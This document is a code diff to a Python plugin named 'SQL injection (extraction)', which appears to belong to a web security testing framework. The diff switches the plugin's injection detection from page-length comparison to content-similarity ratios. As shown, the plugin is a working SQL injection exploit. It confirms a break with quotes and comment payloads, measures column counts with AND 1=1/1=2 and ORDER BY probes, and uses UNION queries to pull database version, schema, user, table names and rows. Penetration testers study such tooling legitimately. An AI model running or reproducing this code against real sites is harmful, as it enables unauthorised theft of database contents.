@@ -1,14 +1,14 @@
 """SQL injection, carried through to the data.
 
-Two break signals are accepted: a database error, or a structural change that a
-closing payload reverses. The second matters because plenty of PHP endpoints
-swallow the driver error and only return a shorter page or a 500. Three comment
-shapes are tried in turn, since a single one does not work everywhere.
+Responses are compared by content similarity, not by byte length. Two pages of
+exactly 733 bytes can differ inside, and a length test cannot see that; a
+SequenceMatcher ratio can. This is the comparison sqlmap relies on.
 
-The column count is measured against two references instead of the page itself:
-AND 1=1 yields rows, AND 1=2 yields none. A valid ORDER BY lands near the first,
-an invalid one near the second, so a swallowed error no longer looks like a
-success. A marker UNION is the fallback.
+The break is accepted when a quote moves the page away from its baseline and a
+comment brings it back. The column count is measured against two references:
+AND 1=1 yields rows, AND 1=2 yields none, and each ORDER BY is scored by which
+of the two it resembles. A marker UNION is the fallback when the references turn
+out to be identical.
 
 Then the readable column is located, and version, schema name, user, table names,
 column names and a few rows are pulled. Every exit writes a trace to
@@ -21,6 +21,7 @@ from the run configuration is used.
 from __future__ import annotations
 
 import re
+from difflib import SequenceMatcher
 from pathlib import Path
 from urllib.parse import parse_qsl, quote, urlencode, urlsplit, urlunsplit
 
@@ -34,6 +35,9 @@ MAX_TABLES = 12
 MAX_ROWS = 5
 
 COMMENTS = ("-- -", "#", "/* - */")
+
+MOVED = 0.90
+SAME = 0.97
 
 MARKERS = (
     "you have an error in your sql syntax",
@@ -61,6 +65,18 @@ def _marker(text: str) -> str:
     return ""
 
 
+def _norm(res) -> str:
+    text = getattr(res, "text", "") or ""
+    return " ".join(text.split())
+
+
+def _ratio(first, second) -> float:
+    left, right = _norm(first), _norm(second)
+    if not left and not right:
+        return 1.0
+    return SequenceMatcher(None, left, right).quick_ratio()
+
+
 def _size(res) -> int:
     body = getattr(res, "body", None)
     if body:
@@ -69,19 +85,15 @@ def _size(res) -> int:
 
 
 def _changed(base, other) -> bool:
-    if other.status >= 500 and base.status < 500:
+    if other.status != base.status:
         return True
-    first, second = _size(base), _size(other)
-    if first < 200:
-        return False
-    return abs(second - first) > max(80, first * 0.25)
+    return _ratio(base, other) < MOVED
 
 
 def _restored(base, other) -> bool:
     if other.status != base.status:
         return False
-    first, second = _size(base), _size(other)
-    return abs(second - first) <= max(40, first * 0.10)
+    return _ratio(base, other) >= SAME
 
 
 def _rebuild(url: str, name: str, value: str) -> str:
@@ -125,7 +137,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.5.0"
+    version = "1.6.0"
     order = 42
     needs = ("crawl",)
 
@@ -154,8 +166,8 @@ class SqliDump(PocPlugin):
             category="poc.sqli", url=str(own or ""), method="GET",
             evidence="\n".join(diag[:40]),
             description="Every parameter of every candidate endpoint was tried "
-                        "with an opening quote and none produced a database error "
-                        "or a reversible change.",
+                        "with an opening quote and none moved the page away from "
+                        "its baseline in a reversible way.",
             impact="Nothing to extract on these endpoints.",
             remediation="Add a parameter or a login if the surface is behind one.",
             cwe="CWE-89", owasp="A03:2021", tags=["sqli", "extraction"])
@@ -182,16 +194,15 @@ class SqliDump(PocPlugin):
                 if broken is None or broken.blocked or broken.error:
                     continue
 
+                moved = _ratio(base, broken)
                 mode = ""
                 if _marker(broken.text):
                     mode = "error"
-                elif _changed(base, broken):
+                elif moved < MOVED:
                     mode = "delta"
                 if not mode:
-                    diag.append(name + quote_char + " base=" + str(base.status)
-                                + "/" + str(_size(base)) + " got="
-                                + str(broken.status) + "/" + str(_size(broken))
-                                + " no-change")
+                    diag.append(name + quote_char + " ratio="
+                                + format(moved, ".3f") + " no-change")
                     continue
 
                 for comment in COMMENTS:
@@ -200,15 +211,16 @@ class SqliDump(PocPlugin):
                                  original + quote_char + comment))
                     if healed is None or healed.error or healed.blocked:
                         continue
-                    if _restored(base, healed):
+                    back = _ratio(base, healed)
+                    if back >= SAME:
                         diag.append(name + quote_char + " mode=" + mode
-                                    + " comment=" + repr(comment) + " healed="
-                                    + str(healed.status) + "/"
-                                    + str(_size(healed)) + " MATCH")
+                                    + " comment=" + repr(comment)
+                                    + " back=" + format(back, ".3f") + " MATCH")
                         return name, quote_char, base, mode, comment
                     if mode == "error" and not _marker(healed.text):
                         diag.append(name + quote_char + " mode=" + mode
                                     + " comment=" + repr(comment)
+                                    + " back=" + format(back, ".3f")
                                     + " marker-gone MATCH")
                         return name, quote_char, base, mode, comment
                 diag.append(name + quote_char + " mode=" + mode
@@ -230,31 +242,30 @@ class SqliDump(PocPlugin):
         off = ctx.http.get(_rebuild(
             url, name, f"{original}{quote_char}{SPACE}AND 1=2{comment}"))
         if on is None or off is None or on.error or off.error:
-            return 0, 0
-        return _size(on), _size(off)
+            return None, None
+        return on, off
 
     def _width(self, ctx: PocContext, url: str, name: str, original: str,
                quote_char: str, comment: str, diag: list) -> int:
-        on_size, off_size = self._refs(ctx, url, name, original, quote_char,
-                                       comment)
-        diag.append("refs on=" + str(on_size) + " off=" + str(off_size))
-
-        if on_size and off_size and abs(on_size - off_size) > 30:
-            width = 0
-            for count in range(1, MAX_COLUMNS + 1):
-                probe = ctx.http.get(_rebuild(
-                    url, name,
-                    f"{original}{quote_char}{SPACE}ORDER BY {count}{comment}"))
-                if probe is None or probe.error or probe.blocked:
-                    break
-                distance_on = abs(_size(probe) - on_size)
-                distance_off = abs(_size(probe) - off_size)
-                if distance_off < distance_on:
-                    break
-                width = count
-            if width:
-                diag.append("width " + str(width) + " by order-ref")
-                return width
+        on, off = self._refs(ctx, url, name, original, quote_char, comment)
+        if on is not None and off is not None:
+            spread = _ratio(on, off)
+            diag.append("refs spread=" + format(spread, ".3f")
+                        + " on=" + str(_size(on)) + " off=" + str(_size(off)))
+            if spread < SAME:
+                width = 0
+                for count in range(1, MAX_COLUMNS + 1):
+                    probe = ctx.http.get(_rebuild(
+                        url, name,
+                        f"{original}{quote_char}{SPACE}ORDER BY {count}{comment}"))
+                    if probe is None or probe.error or probe.blocked:
+                        break
+                    if _ratio(probe, off) > _ratio(probe, on):
+                        break
+                    width = count
+                if width:
+                    diag.append("width " + str(width) + " by order-ref")
+                    return width
 
         cell = f"0x{SEP.encode().hex()}"
         for count in range(1, MAX_COLUMNS + 1):
